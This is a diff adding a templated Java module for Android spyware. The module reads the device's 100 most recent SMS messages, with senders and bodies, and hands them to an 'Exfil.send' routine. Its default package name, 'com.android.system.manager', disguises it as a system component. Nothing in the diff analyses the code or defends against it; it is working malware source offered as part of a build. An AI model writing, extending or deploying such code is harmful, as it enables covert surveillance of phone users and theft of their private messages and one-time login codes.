@@ -1,0 +1,37 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.*;
+import android.database.Cursor;
+import android.provider.Telephony;
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+public class SmsModule {
+    public static void dump(Context ctx) {
+        StringBuilder sb = new StringBuilder("=== SMS ===\n");
+        int count = 0;
+        try {
+            Cursor c = ctx.getContentResolver().query(Telephony.Sms.CONTENT_URI,
+                new String[]{Telephony.Sms.ADDRESS, Telephony.Sms.BODY,
+                             Telephony.Sms.DATE, Telephony.Sms.TYPE},
+                null, null, Telephony.Sms.DATE + " DESC LIMIT 100");
+            if (c != null) {
+                while (c.moveToNext()) {
+                    String type = c.getInt(3) == Telephony.Sms.MESSAGE_TYPE_INBOX ? "IN" : "OUT";
+                    sb.append("[").append(type).append("] ")
+                      .append(c.getString(0)).append(": ")
+                      .append(c.getString(1)).append("\n");
+                    count++;
+                }
+                c.close();
+            } else {
+                sb.append("(cursor null — permission denied or no SMS provider)\n");
+            }
+        } catch (SecurityException se) {
+            sb.append("Permission denied: ").append(se.getMessage()).append("\n");
+        } catch (Exception e) {
+            sb.append("Error: ").append(e.getClass().getSimpleName()).append(" ").append(e.getMessage()).append("\n");
+        }
+        sb.append("Total: ").append(count).append(" messages\n");
+        Exfil.send("SMS", sb.toString());
+    }
+}
